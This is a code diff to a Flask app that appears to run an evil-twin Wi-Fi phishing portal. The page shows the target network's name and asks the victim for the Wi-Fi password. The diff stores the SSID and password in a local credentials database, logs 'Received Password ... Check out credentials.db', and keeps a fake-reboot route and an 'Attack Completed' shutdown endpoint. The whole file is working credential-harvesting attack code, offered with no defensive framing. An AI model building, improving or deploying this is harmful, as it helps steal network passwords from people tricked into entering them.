@@ -7,30 +7,24 @@ from dotenv import load_dotenv
 import signal
 import time
 from werkzeug.exceptions import HTTPException
+from init_db import init_db, INSERT_QUERY
+import logging
 
 
 load_dotenv()
+init_db()
+
+logger = logging.getLogger(__name__)
+logger.setLevel(logging.DEBUG)
+handler = logging.StreamHandler()
+handler.setLevel(logging.DEBUG)
+formatter = logging.Formatter(
+    '\033[92m%(asctime)s - %(name)s - %(levelname)s - %(message)s\033[0m'
+)
+handler.setFormatter(formatter)
+logger.addHandler(handler)
 
 SSID = os.getenv('SSID')
-
-create_table_query = """
-CREATE TABLE IF NOT EXISTS Credentials (
-    id INTEGER PRIMARY KEY AUTOINCREMENT,
-    username TEXT NOT NULL,
-    password TEXT NOT NULL
-);
-"""
-
-insert_query = "INSERT INTO Credentials (username, password) VALUES (?, ?)"
-
-with sqlite3.connect('credentials.db') as connection:
-    cursor = connection.cursor()
-    cursor.execute(create_table_query)
-    connection.commit()
-
-def print_info(msg):
-    print(f"[INFO] \033[91m{msg}\033[0m")
-
 
 app = Flask(__name__)
 
@@ -42,9 +36,9 @@ def index():
         if password1 == password2:
             with sqlite3.connect('credentials.db') as connection:
                 cursor = connection.cursor()
-                cursor.execute(insert_query, (password1, password2))
+                cursor.execute(INSERT_QUERY, (SSID, password1))
                 connection.commit()
-            print_info("Received Password")
+            logger.info(f"Received Password for {SSID}! Check out credentials.db")
             return render_template('index.html', ssid=SSID, valid_form=True)
         else:
             return render_template('index.html', ssid=SSID, valid_form=False,
@@ -57,7 +51,7 @@ def fake_reboot():
 
 @app.route('/shutdown_endpoint', methods=['POST'])
 def handle_shutdown():
-    print_info("Attack Completed: Shutting Down...")
+    logger.info("Attack Completed! Shutting Down...")
     time.sleep(3)
     os.kill(os.getpid(), signal.SIGINT)
     return "Server is shutting down...", 200
